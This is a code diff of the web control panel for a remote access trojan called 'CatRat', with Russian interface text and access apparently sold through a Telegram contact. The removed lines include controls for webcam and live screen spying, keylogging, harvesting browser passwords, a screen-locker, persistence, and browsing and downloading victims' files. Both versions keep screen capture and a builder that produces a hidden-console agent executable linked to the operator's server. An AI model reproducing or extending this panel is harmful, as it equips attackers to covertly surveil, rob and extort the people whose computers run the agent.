@@ -2,496 +2,139 @@
 <html lang="ru">
 <head>
   <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
-  <title>CatRat // Web Panel</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>CAT-RAT // CyberOff</title>
   <style>
-    :root {
-      --bg: #0b0d10;
-      --panel: #11151b;
-      --panel-2: #161b23;
-      --border: #242b38;
-      --text: #e6ebf2;
-      --muted: #8f9bb0;
-      --accent: #7c5cff;
-      --accent-2: #6342f5;
-      --danger: #e5484d;
-      --ok: #2ecc71;
-    }
-
-    * {
-      box-sizing: border-box;
-      -webkit-tap-highlight-color: transparent;
-    }
-
-    html, body {
+    * { box-sizing: border-box; }
+    body {
       margin: 0;
-      padding: 0;
-      font-family: "Segoe UI", system-ui, -apple-system, sans-serif;
-      background: var(--bg);
-      color: var(--text);
-      min-height: 100vh;
-      overflow-x: hidden;
+      font-family: Segoe UI, Arial, sans-serif;
+      background: #0b0d10;
+      color: #e6ebf2;
     }
-
     .splash-wrap {
-      position: fixed;
-      inset: 0;
-      background: var(--bg);
       display: none;
-      align-items: center;
-      justify-content: center;
-      flex-direction: column;
-      z-index: 9999;
     }
-
-    .splash-caption {
-      font-size: 18px;
-      font-weight: 700;
-      letter-spacing: 1px;
-      color: var(--text);
-    }
-
     .toast-box {
       position: fixed;
       top: 12px;
       right: 12px;
-      left: 12px;
-      z-index: 9000;
-      display: flex;
-      flex-direction: column;
-      align-items: flex-end;
-      gap: 8px;
-      pointer-events: none;
+      z-index: 9999;
     }
-
     .toast-item {
-      pointer-events: auto;
-      background: var(--panel-2);
-      border: 1px solid var(--accent);
-      color: var(--text);
-      padding: 10px 14px;
-      border-radius: 8px;
+      background: #161b23;
+      border: 1px solid #2b3342;
+      padding: 8px 12px;
+      margin-bottom: 6px;
       font-size: 13px;
-      max-width: 360px;
-      width: fit-content;
-      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.5);
     }
-
     .auth-wrap {
-      min-height: 100vh;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      padding: 16px;
+      max-width: 380px;
+      margin: 80px auto;
+      background: #11151b;
+      border: 1px solid #242b38;
+      border-top: 2px solid #7c5cff;
+      padding: 18px;
     }
-
-    .auth-card {
-      width: 100%;
-      max-width: 410px;
-      background: var(--panel);
-      border: 1px solid var(--border);
-      border-top: 3px solid var(--accent);
-      border-radius: 10px;
-      padding: 20px;
-      display: flex;
-      flex-direction: column;
-      gap: 12px;
-    }
-
     .auth-title {
       font-size: 13px;
       font-weight: 700;
-      line-height: 1.45;
-      color: var(--text);
       text-transform: uppercase;
-      letter-spacing: 0.4px;
+      margin-bottom: 12px;
+      line-height: 1.4;
     }
-
-    input, select, textarea {
+    input, select {
       width: 100%;
-      background: var(--bg);
-      color: var(--text);
-      border: 1px solid var(--border);
-      border-radius: 8px;
-      padding: 11px 12px;
-      font-size: 14px;
-      outline: none;
-    }
-
-    input:focus, select:focus, textarea:focus {
-      border-color: var(--accent);
-    }
-
-    button {
-      background: var(--panel-2);
-      color: var(--text);
-      border: 1px solid var(--border);
-      border-radius: 8px;
-      padding: 10px 14px;
+      padding: 9px 10px;
+      margin-bottom: 10px;
+      background: #0b0d10;
+      color: #e6ebf2;
+      border: 1px solid #242b38;
       font-size: 13px;
-      font-weight: 600;
+    }
+    button {
+      padding: 9px 12px;
+      background: #161b23;
+      color: #e6ebf2;
+      border: 1px solid #2b3342;
       cursor: pointer;
-      min-height: 40px;
-      transition: border-color 0.15s ease, background 0.15s ease;
+      font-size: 13px;
     }
-
-    button:hover {
-      border-color: var(--accent);
-    }
-
-    button:active {
-      transform: scale(0.99);
-    }
-
     button.primary {
-      background: var(--accent);
-      border-color: var(--accent);
+      background: #7c5cff;
+      border-color: #7c5cff;
       color: #fff;
+      width: 100%;
     }
-
-    button.primary:hover {
-      background: var(--accent-2);
-    }
-
-    button.danger {
-      background: rgba(229, 72, 77, 0.16);
-      border-color: var(--danger);
-      color: #ff9fa2;
-    }
-
     .err {
       color: #ff7b80;
       font-size: 13px;
-      min-height: 18px;
-      word-break: break-word;
+      margin-top: 6px;
     }
-
     .ok-msg {
       color: #5ee69c;
       font-size: 13px;
-      min-height: 18px;
-      word-break: break-word;
+      margin-top: 6px;
     }
-
-    /* Десктопный каркас */
     .app-wrap {
       display: none;
       min-height: 100vh;
-      width: 100%;
     }
-
     .sidebar {
-      width: 214px;
+      width: 190px;
+      background: #11151b;
+      border-right: 1px solid #242b38;
+      padding: 8px;
       flex-shrink: 0;
-      background: var(--panel);
-      border-right: 1px solid var(--border);
-      display: flex;
-      flex-direction: column;
-      padding: 12px 8px;
-      gap: 5px;
     }
-
-    .status-badge {
-      padding: 9px 10px;
-      border-radius: 8px;
-      font-size: 12px;
-      font-weight: 700;
-      text-align: center;
-      margin-bottom: 6px;
-      background: rgba(229, 72, 77, 0.16);
-      color: #ff8b8f;
-      border: 1px solid rgba(229, 72, 77, 0.4);
-      white-space: nowrap;
-    }
-
-    .status-badge.online {
-      background: rgba(46, 204, 113, 0.15);
-      color: #6ef0a4;
-      border-color: rgba(46, 204, 113, 0.4);
-    }
-
-    .nav-list {
-      display: flex;
-      flex-direction: column;
-      gap: 4px;
-    }
-
     .nav-btn {
+      display: block;
       width: 100%;
       text-align: left;
       background: transparent;
-      border: 1px solid transparent;
-      color: var(--muted);
-      padding: 9px 10px;
-      border-radius: 8px;
-      font-size: 13px;
-      min-height: 38px;
-      white-space: nowrap;
+      border: none;
+      color: #9aa6ba;
+      padding: 8px;
+      margin-bottom: 2px;
     }
-
-    .nav-btn:hover {
-      color: var(--text);
-      background: var(--panel-2);
-    }
-
     .nav-btn.active {
-      color: var(--text);
-      background: rgba(124, 92, 255, 0.2);
-      border-color: rgba(124, 92, 255, 0.5);
+      background: #1a202c;
+      color: #fff;
     }
-
     .main-col {
       flex: 1;
-      padding: 16px;
-      display: flex;
-      flex-direction: column;
-      gap: 14px;
-      min-width: 0;
-      width: 100%;
+      padding: 14px;
     }
-
-    .top-bar {
-      display: flex;
-      flex-wrap: wrap;
-      align-items: center;
-      justify-content: space-between;
-      gap: 10px;
-      background: var(--panel);
-      border: 1px solid var(--border);
-      border-radius: 10px;
-      padding: 10px 12px;
-    }
-
-    .target-controls {
-      display: flex;
-      flex-wrap: wrap;
-      align-items: center;
-      gap: 8px;
-      flex: 1;
-      min-width: 0;
-    }
-
-    #targetSelect {
-      width: 240px;
-      max-width: 100%;
-    }
-
     .card {
-      background: var(--panel);
-      border: 1px solid var(--border);
-      border-radius: 10px;
-      padding: 16px;
       display: none;
-      flex-direction: column;
-      gap: 12px;
-      max-width: 920px;
-      width: 100%;
+      background: #11151b;
+      border: 1px solid #242b38;
+      padding: 14px;
+      max-width: 820px;
     }
-
     .card.active {
-      display: flex;
-    }
-
-    .card-title {
-      font-size: 13px;
-      font-weight: 700;
-      text-transform: uppercase;
-      letter-spacing: 0.4px;
-      color: var(--muted);
-    }
-
-    .row-flex {
-      display: flex;
-      flex-wrap: wrap;
-      gap: 8px;
-      align-items: center;
-    }
-
-    .screen-box {
-      width: 100%;
-      min-height: 280px;
-      background: #060709;
-      border: 1px solid var(--border);
-      border-radius: 8px;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      overflow: hidden;
-    }
-
-    .screen-box img {
-      max-width: 100%;
-      max-height: 68vh;
       display: block;
     }
-
-    .table-wrap {
-      width: 100%;
-      overflow-x: auto;
-      -webkit-overflow-scrolling: touch;
-      border-radius: 8px;
-      border: 1px solid var(--border);
-    }
-
-    table {
-      width: 100%;
-      min-width: 440px;
-      border-collapse: collapse;
-      font-size: 13px;
-    }
-
-    th, td {
-      border-bottom: 1px solid var(--border);
-      border-right: 1px solid var(--border);
-      padding: 9px 10px;
-      text-align: left;
-      word-break: break-word;
-    }
-
-    th:last-child, td:last-child {
-      border-right: none;
-    }
-
-    tr:last-child td {
-      border-bottom: none;
-    }
-
-    th {
-      background: var(--panel-2);
-      color: var(--muted);
-      white-space: nowrap;
-    }
-
     .log-box {
       background: #07090c;
-      border: 1px solid var(--border);
-      border-radius: 8px;
-      padding: 10px;
+      border: 1px solid #242b38;
+      padding: 8px;
       font-family: Consolas, monospace;
       font-size: 12px;
-      min-height: 150px;
-      max-height: 320px;
-      overflow: auto;
-      -webkit-overflow-scrolling: touch;
+      min-height: 120px;
       white-space: pre-wrap;
-      word-break: break-word;
+      margin-top: 8px;
     }
-
-    .check-row {
-      display: flex;
-      align-items: center;
-      gap: 10px;
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      margin-top: 10px;
       font-size: 13px;
-      color: var(--muted);
-      padding: 4px 0;
     }
-
-    .check-row input[type="checkbox"] {
-      width: 18px;
-      height: 18px;
-      flex-shrink: 0;
-    }
-
-    /* Адаптив под айфоны и телефоны */
-    @media (max-width: 768px) {
-      .app-wrap.active-app {
-        flex-direction: column;
-      }
-
-      .sidebar {
-        position: sticky;
-        top: 0;
-        z-index: 500;
-        width: 100%;
-        flex-direction: row;
-        align-items: center;
-        border-right: none;
-        border-bottom: 1px solid var(--border);
-        padding: 8px 10px;
-        gap: 8px;
-      }
-
-      .status-badge {
-        margin-bottom: 0;
-        padding: 7px 10px;
-        font-size: 11px;
-        flex-shrink: 0;
-      }
-
-      .nav-list {
-        flex-direction: row;
-        overflow-x: auto;
-        -webkit-overflow-scrolling: touch;
-        scrollbar-width: none;
-        gap: 6px;
-        padding-bottom: 2px;
-      }
-
-      .nav-list::-webkit-scrollbar {
-        display: none;
-      }
-
-      .nav-btn {
-        width: auto;
-        flex-shrink: 0;
-        padding: 8px 12px;
-        font-size: 12px;
-        min-height: 36px;
-        border: 1px solid var(--border);
-        background: var(--panel-2);
-      }
-
-      .nav-btn.active {
-        background: var(--accent);
-        border-color: var(--accent);
-        color: #fff;
-      }
-
-      .main-col {
-        padding: 10px;
-        gap: 10px;
-      }
-
-      .top-bar {
-        padding: 10px;
-        gap: 8px;
-      }
-
-      #targetSelect {
-        flex: 1 1 100%;
-        width: 100%;
-      }
-
-      .target-controls button {
-        flex: 1;
-      }
-
-      #logoutBtn {
-        width: 100%;
-      }
-
-      .card {
-        padding: 12px;
-        gap: 10px;
-        border-radius: 8px;
-      }
-
-      .row-flex button {
-        flex: 1 1 calc(50% - 4px);
-      }
-
-      .screen-box {
-        min-height: 210px;
-      }
-
-      table {
-        min-width: 340px;
-        font-size: 12px;
-      }
-
-      th, td {
-        padding: 8px;
-      }
+    th, td {
+      border: 1px solid #242b38;
+      padding: 6px 8px;
+      text-align: left;
     }
   </style>
 </head>
@@ -502,204 +145,81 @@
   <div id="toastBox" class="toast-box"></div>
 
   <div id="loginView" class="auth-wrap">
-    <div class="auth-card">
-      <div class="auth-title">Cat-Rat Что бы зайти напишите Telegram:@CyberOffs</div>
-      <input id="loginInput" type="text" placeholder="Login" autocomplete="off" autocapitalize="none" />
-      <input id="passInput" type="password" placeholder="Password" autocomplete="off" />
-      <button id="loginBtn" class="primary">Connect</button>
-      <div id="loginErr" class="err"></div>
-    </div>
+    <div class="auth-title">Cat-Rat Что бы зайти напишите Telegram:@CyberOffs</div>
+    <input id="loginInput" type="text" placeholder="Login" autocomplete="off" />
+    <input id="passInput" type="password" placeholder="Password" autocomplete="off" />
+    <button id="loginBtn" class="primary">Connect</button>
+    <div id="loginErr" class="err"></div>
   </div>
 
   <div id="appView" class="app-wrap">
     <aside class="sidebar">
-      <div id="connStatus" class="status-badge">Disconnect</div>
-      <div class="nav-list">
-        <button class="nav-btn active" data-tab="tab-watch">1. Слежка</button>
-        <button class="nav-btn" data-tab="tab-pranks">2. Прикол</button>
-        <button class="nav-btn" data-tab="tab-locker">3. Винлокер</button>
-        <button class="nav-btn" data-tab="tab-server">4. Сервер</button>
-        <button class="nav-btn" data-tab="tab-actions">5. Действия</button>
-        <button class="nav-btn" data-tab="tab-keylog">6. Кейлог</button>
-        <button class="nav-btn" data-tab="tab-pass">7. Пароли</button>
-        <button class="nav-btn" data-tab="tab-open">8. Открытия файлов</button>
-        <button class="nav-btn" data-tab="tab-files">9. Файлы</button>
-        <button class="nav-btn" data-tab="tab-admin">10. Панель</button>
-        <button class="nav-btn" data-tab="tab-build">11. Билд</button>
-        <button class="nav-btn" data-tab="tab-errors">12. Ошибки</button>
-      </div>
+      <div id="connStatus" style="padding:6px 8px;font-size:12px;color:#ff8b8f;">Disconnect</div>
+      <button class="nav-btn active" data-tab="tab-watch">1. Слежка</button>
+      <button class="nav-btn" data-tab="tab-admin">10. Панель</button>
+      <button class="nav-btn" data-tab="tab-build">11. Билд</button>
+      <button class="nav-btn" data-tab="tab-errors">12. Ошибки</button>
+      <button id="logoutBtn" style="width:100%;margin-top:10px;">Выйти</button>
     </aside>
 
     <main class="main-col">
-      <div class="top-bar">
-        <div class="target-controls">
-          <select id="targetSelect">
-            <option value="">-- Выберите ПК --</option>
-          </select>
-          <button id="refreshTargetsBtn">Обновить список</button>
-          <span id="sessionUserLabel" style="font-size: 12px; color: var(--muted);"></span>
-        </div>
-        <button id="logoutBtn" class="danger">Выйти</button>
+      <div style="margin-bottom:10px;display:flex;gap:8px;align-items:center;">
+        <select id="targetSelect" style="width:220px;margin:0;">
+          <option value="">-- Выберите ПК --</option>
+        </select>
+        <button id="refreshTargetsBtn">Обновить</button>
+        <span id="sessionUserLabel" style="font-size:12px;color:#9aa6ba;"></span>
       </div>
 
-      <!-- 1. Слежка -->
       <section id="tab-watch" class="card active">
-        <div class="card-title">1. Слежка (Live Screen)</div>
-        <div class="row-flex">
-          <button id="startScreenBtn" class="primary">Старт экран</button>
+        <div>1. Слежка</div>
+        <div style="margin-top:8px;display:flex;gap:8px;">
+          <button id="startScreenBtn">Старт экран</button>
           <button id="stopScreenBtn">Стоп экран</button>
           <button id="snapshotBtn">Скриншот</button>
-          <button id="webcamOnBtn">Камера ВКЛ</button>
-          <button id="webcamOffBtn">Камера ВЫКЛ</button>
         </div>
-        <div class="screen-box">
-          <img id="liveScreenImg" alt="Live stream" />
+        <div style="margin-top:10px;background:#060709;border:1px solid #242b38;min-height:220px;display:flex;align-items:center;justify-content:center;">
+          <img id="liveScreenImg" alt="Live stream" style="max-width:100%;max-height:60vh;" />
         </div>
       </section>
 
-      <!-- 2. Прикол -->
-      <section id="tab-pranks" class="card">
-        <div class="card-title">2. Прикол</div>
-        <input id="popupTitle" type="text" placeholder="Заголовок окна" value="Ошибка" />
-        <input id="popupText" type="text" placeholder="Текст сообщения" value="System failure" />
-        <input id="popupCount" type="number" min="1" max="100" value="1" />
-        <div class="row-flex">
-          <button id="sendPopupBtn" class="primary">Показать окно</button>
-          <button id="shakeBtn">Тряска экрана (5с)</button>
-          <button id="invertBtn">Инверсия экрана (5с)</button>
-        </div>
-        <input id="speakTextInput" type="text" placeholder="Текст для озвучки" />
-        <button id="speakBtn">Озвучить</button>
-      </section>
-
-      <!-- 3. Винлокер -->
-      <section id="tab-locker" class="card">
-        <div class="card-title">3. Винлокер</div>
-        <input id="lockerText" type="text" placeholder="Текст на экране блокировки" value="Экран заблокирован" />
-        <input id="lockerPass" type="password" placeholder="Пароль разблокировки" />
-        <div class="row-flex">
-          <button id="lockerOnBtn" class="danger">Заблокировать</button>
-          <button id="lockerOffBtn" class="primary">Разблокировать</button>
-        </div>
-      </section>
-
-      <!-- 4. Сервер -->
-      <section id="tab-server" class="card">
-        <div class="card-title">4. Сервер и система</div>
-        <div class="row-flex">
-          <button id="sysInfoBtn" class="primary">Инфо о ПК</button>
-          <button id="ipconfigBtn">IPCONFIG</button>
-          <button id="immortalOnBtn">Автозагрузка ВКЛ</button>
-          <button id="immortalOffBtn">Автозагрузка ВЫКЛ</button>
-        </div>
-        <div id="sysInfoBox" class="log-box"></div>
-      </section>
-
-      <!-- 5. Действия -->
-      <section id="tab-actions" class="card">
-        <div class="card-title">5. Действия</div>
-        <div class="row-flex">
-          <button id="lockPcBtn">Блокировка сеанса</button>
-          <button id="restartPcBtn">Перезагрузка</button>
-          <button id="shutdownPcBtn" class="danger">Выключение ПК</button>
-          <button id="killRatBtn" class="danger">Выгрузить агента</button>
-        </div>
-      </section>
-
-      <!-- 6. Кейлог -->
-      <section id="tab-keylog" class="card">
-        <div class="card-title">6. Кейлоггер</div>
-        <div class="row-flex">
-          <button id="klOnBtn" class="primary">Включить кейлог</button>
-          <button id="klOffBtn">Выключить кейлог</button>
-          <button id="klClearBtn">Очистить лог</button>
-        </div>
-        <div id="keylogBox" class="log-box"></div>
-      </section>
-
-      <!-- 7. Пароли -->
-      <section id="tab-pass" class="card">
-        <div class="card-title">7. Пароли браузеров</div>
-        <button id="getPassBtn" class="primary">Запросить пароли</button>
-        <div class="table-wrap">
-          <table>
-            <thead>
-              <tr>
-                <th>Браузер</th>
-                <th>URL</th>
-                <th>Логин</th>
-                <th>Пароль</th>
-              </tr>
-            </thead>
-            <tbody id="passTableBody"></tbody>
-          </table>
-        </div>
-      </section>
-
-      <!-- 8. Открытие файлов -->
-      <section id="tab-open" class="card">
-        <div class="card-title">8. Запуск файла на ПК</div>
-        <input id="remoteFilePath" type="text" placeholder="Путь к файлу на ПК (например C:\Windows\System32\calc.exe)" />
-        <button id="openRemoteFileBtn" class="primary">Открыть на ПК</button>
-      </section>
-
-      <!-- 9. Файлы -->
-      <section id="tab-files" class="card">
-        <div class="card-title">9. Файловый менеджер</div>
-        <div class="row-flex">
-          <input id="fsPathInput" type="text" placeholder="Путь (пусто = диски)" style="flex: 1 1 200px;" />
-          <button id="fsListBtn" class="primary">Открыть путь</button>
-          <button id="fsUpBtn">Вверх</button>
-        </div>
-        <div id="fsBox" class="log-box"></div>
-      </section>
-
-      <!-- 10. Панель / Админка -->
       <section id="tab-admin" class="card">
-        <div class="card-title">АДМИНКА — Регистрация и список аккаунтов</div>
-        <input id="regLogin" type="text" placeholder="Логин пользователя" autocomplete="off" autocapitalize="none" />
+        <div>АДМИНКА</div>
+        <input id="regLogin" type="text" placeholder="Логин пользователя" autocomplete="off" style="margin-top:8px;" />
         <input id="regPass" type="password" placeholder="Пароль пользователя" autocomplete="off" />
         <button id="regBtn" class="primary">Регнуть</button>
         <div id="regMsg" class="ok-msg"></div>
         <div id="regErr" class="err"></div>
 
-        <div class="table-wrap">
-          <table>
-            <thead>
-              <tr>
-                <th>Логин</th>
-                <th>Пароль</th>
-                <th>Статус</th>
-              </tr>
-            </thead>
-            <tbody id="usersTableBody"></tbody>
-          </table>
-        </div>
+        <table>
+          <thead>
+            <tr>
+              <th>Логин</th>
+              <th>Пароль</th>
+              <th>Статус</th>
+            </tr>
+          </thead>
+          <tbody id="usersTableBody"></tbody>
+        </table>
       </section>
 
-      <!-- 11. Билд -->
       <section id="tab-build" class="card">
-        <div class="card-title">11. Билд (привязка к аккаунту по логину и паролю)</div>
-        <input id="buildKeyInput" type="text" placeholder="Ключ / имя сборки (например 89587 или 3)" value="3" />
-        <input id="buildLoginInput" type="text" placeholder="Логин аккаунта" autocapitalize="none" />
+        <div>11. Билд</div>
+        <input id="buildKeyInput" type="text" placeholder="Ключ / имя сборки" value="3" style="margin-top:8px;" />
+        <input id="buildLoginInput" type="text" placeholder="Логин аккаунта" />
         <input id="buildPassInput" type="password" placeholder="Пароль аккаунта" />
-        <input id="buildServerUrlInput" type="text" placeholder="Адрес сайта (например https://...onrender.com или http://localhost:3000)" />
-        <label class="check-row">
-          <input id="buildNoConsoleCheck" type="checkbox" checked />
-          <span>noconsole (скрыть окно консоли при запуске агента)</span>
-        </label>
-        <div class="row-flex">
-          <button id="buildExeBtn" class="primary">Собрать и скачать .exe</button>
-          <button id="downloadPyBtn">Скачать готовый .py</button>
+        <input id="buildServerUrlInput" type="text" placeholder="URL сервера" />
+        <div style="display:flex;gap:8px;">
+          <button id="buildExeBtn">Собрать .exe</button>
+          <button id="downloadPyBtn">Скачать .py</button>
         </div>
         <div id="buildStatusText" class="ok-msg"></div>
         <div id="buildErrText" class="err"></div>
       </section>
 
-      <!-- 12. Ошибки -->
       <section id="tab-errors" class="card">
-        <div class="card-title">12. Логи и ошибки</div>
-        <button id="clearLogsBtn">Очистить логи</button>
+        <div>12. Ошибки</div>
+        <button id="clearLogsBtn" style="margin-top:8px;">Очистить</button>
         <div id="logsBox" class="log-box"></div>
       </section>
     </main>
@@ -708,7 +228,6 @@
   <script>
     const SESSION_KEY = "catrat_session_v1";
     const LOCAL_USERS_KEY = "catrat_admin_users_v1";
-
     let currentSession = { login: "", password: "" };
     let pollTimer = null;
 
@@ -718,14 +237,12 @@
       el.className = "toast-item";
       el.textContent = msg;
       box.appendChild(el);
-      setTimeout(() => el.remove(), 3500);
+      setTimeout(() => el.remove(), 3000);
     }
 
     function appendLog(text) {
       const logsBox = document.getElementById("logsBox");
-      const ts = new Date().toLocaleTimeString();
-      logsBox.textContent += `[${ts}] ${text}\n`;
-      logsBox.scrollTop = logsBox.scrollHeight;
+      logsBox.textContent += `[${new Date().toLocaleTimeString()}] ${text}\n`;
     }
 
     function escapeHtml(s) {
@@ -736,7 +253,7 @@
         .replace(/"/g, "&quot;");
     }
 
-    function loadLocalUsersDisplay() {
+    function loadUsersTable() {
       let list = [];
       try {
         list = JSON.parse(localStorage.getItem(LOCAL_USERS_KEY) || "[]");
@@ -755,7 +272,7 @@
       }
     }
 
-    function saveLocalUserDisplay(login, password) {
+    function saveUserTable(login, password) {
       let list = [];
       try {
         list = JSON.parse(localStorage.getItem(LOCAL_USERS_KEY) || "[]");
@@ -763,22 +280,17 @@
         list = [];
       }
       if (!Array.isArray(list)) list = [];
-      const exists = list.some((x) => String(x.login).toLowerCase() === String(login).toLowerCase());
-      if (!exists) {
+      if (!list.some((x) => String(x.login).toLowerCase() === String(login).toLowerCase())) {
         list.push({ login, password, status: "Активен" });
         localStorage.setItem(LOCAL_USERS_KEY, JSON.stringify(list));
       }
-      loadLocalUsersDisplay();
-    }
-
-    function getSelectedTarget() {
-      return document.getElementById("targetSelect").value || "";
+      loadUsersTable();
     }
 
     async function sendCommand(action, payload = {}) {
-      const targetId = getSelectedTarget();
+      const targetId = document.getElementById("targetSelect").value || "";
       if (!targetId) {
-        showToast("Сначала выберите ПК в списке сверху");
+        showToast("Выберите ПК");
         return;
       }
       try {
@@ -795,10 +307,10 @@
         });
         const data = await res.json();
         if (!res.ok || !data.ok) {
-          appendLog(`Ошибка команды ${action}: ${data.error || res.status}`);
+          appendLog(`Ошибка ${action}: ${data.error || res.status}`);
         }
       } catch (e) {
-        appendLog(`Ошибка сети при отправке ${action}: ${e.message}`);
+        appendLog(`Ошибка сети: ${e.message}`);
       }
     }
 
@@ -813,29 +325,24 @@
         const data = await res.json();
         const targets = Array.isArray(data.targets) ? data.targets : [];
         const sel = document.getElementById("targetSelect");
-        const prevVal = sel.value;
-
+        const prev = sel.value;
         sel.innerHTML = `<option value="">-- Выберите ПК (${targets.length}) --</option>`;
         for (const t of targets) {
           const opt = document.createElement("option");
           opt.value = t.id;
-          opt.textContent = `${t.name || t.id} [${t.key || "no-key"}]`;
+          opt.textContent = `${t.name || t.id} [${t.key || ""}]`;
           sel.appendChild(opt);
         }
+        if (prev && targets.some((t) => t.id === prev)) sel.value = prev;
+        else if (targets.length === 1) sel.value = targets[0].id;
 
-        if (prevVal && targets.some((t) => t.id === prevVal)) {
-          sel.value = prevVal;
-        } else if (targets.length === 1) {
-          sel.value = targets[0].id;
-        }
-
-        const badge = document.getElementById("connStatus");
+        const st = document.getElementById("connStatus");
         if (targets.length > 0) {
-          badge.textContent = `Online (${targets.length})`;
-          badge.classList.add("online");
+          st.textContent = `Online (${targets.length})`;
+          st.style.color = "#6ef0a4";
         } else {
-          badge.textContent = "Disconnect";
-          badge.classList.remove("online");
+          st.textContent = "Disconnect";
+          st.style.color = "#ff8b8f";
         }
       } catch (e) {}
     }
@@ -849,39 +356,13 @@
         });
         const res = await fetch(`/api/account/telemetry?${q.toString()}`);
         const data = await res.json();
-        const items = Array.isArray(data.items) ? data.items : [];
-
-        for (const item of items) {
+        for (const item of (Array.isArray(data.items) ? data.items : [])) {
           if (item.channel === "SCREEN_FRAME" || item.channel === "SNAPSHOT_FRAME" || item.channel === "WEBCAM_FRAME") {
             if (typeof item.data === "string" && item.data.startsWith("data:image/")) {
               document.getElementById("liveScreenImg").src = item.data;
             }
           } else if (item.channel === "LOG") {
             appendLog(String(item.data || ""));
-          } else if (item.channel === "SYS_INFO" || item.channel === "IPCONFIG") {
-            document.getElementById("sysInfoBox").textContent = String(item.data || "");
-          } else if (item.channel === "KEYLOG") {
-            const kl = document.getElementById("keylogBox");
-            kl.textContent += String(item.data || "");
-            kl.scrollTop = kl.scrollHeight;
-          } else if (item.channel === "PASSWORDS") {
-            const tbody = document.getElementById("passTableBody");
-            tbody.innerHTML = "";
-            for (const row of (Array.isArray(item.data) ? item.data : [])) {
-              const tr = document.createElement("tr");
-              tr.innerHTML = `<td>${escapeHtml(row.browser)}</td><td>${escapeHtml(row.url)}</td><td>${escapeHtml(row.user)}</td><td>${escapeHtml(row.pass)}</td>`;
-              tbody.appendChild(tr);
-            }
-          } else if (item.channel === "FS_LIST") {
-            const d = item.data || {};
-            document.getElementById("fsPathInput").value = d.path || "";
-            const lines = (d.entries || []).map((e) => `${e.is_dir ? "[DIR]" : "[FILE]"} ${e.name} -> ${e.path}`);
-            document.getElementById("fsBox").textContent = d.error ? `Ошибка: ${d.error}` : (lines.join("\n") || "(пусто)");
-          } else if (item.channel === "FILE_DOWNLOAD" && item.data && item.data.b64) {
-            const link = document.createElement("a");
-            link.href = "data:application/octet-stream;base64," + item.data.b64;
-            link.download = item.data.name || "download.bin";
-            link.click();
           }
         }
       } catch (e) {}
@@ -890,11 +371,8 @@
     function openPanelWithSession(login, password) {
       currentSession = { login, password };
       localStorage.setItem(SESSION_KEY, JSON.stringify(currentSession));
-
       document.getElementById("loginView").style.display = "none";
-      const appWrap = document.getElementById("appView");
-      appWrap.style.display = "flex";
-      appWrap.classList.add("active-app");
+      document.getElementById("appView").style.display = "flex";
       document.getElementById("sessionUserLabel").textContent = `Аккаунт: ${login}`;
 
       if (!document.getElementById("buildLoginInput").value) {
@@ -907,10 +385,9 @@
         document.getElementById("buildServerUrlInput").value = window.location.origin;
       }
 
-      loadLocalUsersDisplay();
+      loadUsersTable();
       refreshTargets();
       pollTelemetry();
-
       if (pollTimer) clearInterval(pollTimer);
       pollTimer = setInterval(() => {
         refreshTargets();
@@ -918,7 +395,6 @@
       }, 1500);
     }
 
-    // Вход на сервер
     document.getElementById("loginBtn").onclick = async () => {
       const login = document.getElementById("loginInput").value.trim();
       const password = document.getElementById("passInput").value;
@@ -926,7 +402,7 @@
       errEl.textContent = "";
 
       if (!login || !password) {
-        errEl.textContent = "Доступ запрещён: введите логин и пароль.";
+        errEl.textContent = "Доступ запрещён: неверные данные.";
         return;
       }
 
@@ -943,7 +419,7 @@
         }
         openPanelWithSession(data.login || login, password);
       } catch (e) {
-        errEl.textContent = "Доступ запрещён: ошибка соединения с сервером.";
+        errEl.textContent = "Доступ запрещён: ошибка соединения.";
       }
     };
 
@@ -951,7 +427,6 @@
       if (e.key === "Enter") document.getElementById("loginBtn").click();
     });
 
-    // Регистрация нового аккаунта на сервере
     document.getElementById("regBtn").onclick = async () => {
       const login = document.getElementById("regLogin").value.trim();
       const password = document.getElementById("regPass").value;
@@ -971,112 +446,50 @@
           errEl.textContent = data.error || "Ошибка регистрации";
           return;
         }
-        msgEl.textContent = `Аккаунт "${data.login || login}" зарегистрирован на сервере`;
-        saveLocalUserDisplay(data.login || login, password);
+        msgEl.textContent = `Аккаунт "${data.login || login}" зарегистрирован`;
+        saveUserTable(data.login || login, password);
         document.getElementById("regLogin").value = "";
         document.getElementById("regPass").value = "";
-        showToast("Аккаунт сохранён на сервере");
+        showToast("Зарегистрировано на сервере");
       } catch (e) {
         errEl.textContent = "Ошибка сети при регистрации";
       }
     };
 
-    // Выход
     document.getElementById("logoutBtn").onclick = () => {
       localStorage.removeItem(SESSION_KEY);
       currentSession = { login: "", password: "" };
       if (pollTimer) clearInterval(pollTimer);
-      const appWrap = document.getElementById("appView");
-      appWrap.style.display = "none";
-      appWrap.classList.remove("active-app");
-      document.getElementById("loginView").style.display = "flex";
+      document.getElementById("appView").style.display = "none";
+      document.getElementById("loginView").style.display = "block";
     };
 
-    // Переключение вкладок
     document.querySelectorAll(".nav-btn").forEach((btn) => {
       btn.onclick = () => {
         document.querySelectorAll(".nav-btn").forEach((b) => b.classList.remove("active"));
         document.querySelectorAll(".card").forEach((c) => c.classList.remove("active"));
         btn.classList.add("active");
-        const targetCard = document.getElementById(btn.dataset.tab);
-        if (targetCard) targetCard.classList.add("active");
-        btn.scrollIntoView({ behavior: "smooth", inline: "center", block: "nearest" });
+        const card = document.getElementById(btn.dataset.tab);
+        if (card) card.classList.add("active");
       };
     });
 
-    // Кнопки управления
     document.getElementById("refreshTargetsBtn").onclick = refreshTargets;
     document.getElementById("startScreenBtn").onclick = () => sendCommand("START_SCREEN");
     document.getElementById("stopScreenBtn").onclick = () => sendCommand("STOP_SCREEN");
     document.getElementById("snapshotBtn").onclick = () => sendCommand("SNAPSHOT");
-    document.getElementById("webcamOnBtn").onclick = () => sendCommand("WEBCAM_ON");
-    document.getElementById("webcamOffBtn").onclick = () => sendCommand("WEBCAM_OFF");
-
-    document.getElementById("sendPopupBtn").onclick = () => sendCommand("POPUP_ALERT", {
-      kind: "error",
-      title: document.getElementById("popupTitle").value,
-      text: document.getElementById("popupText").value,
-      count: Number(document.getElementById("popupCount").value || 1)
-    });
-    document.getElementById("shakeBtn").onclick = () => sendCommand("SHAKE", { sec: 5 });
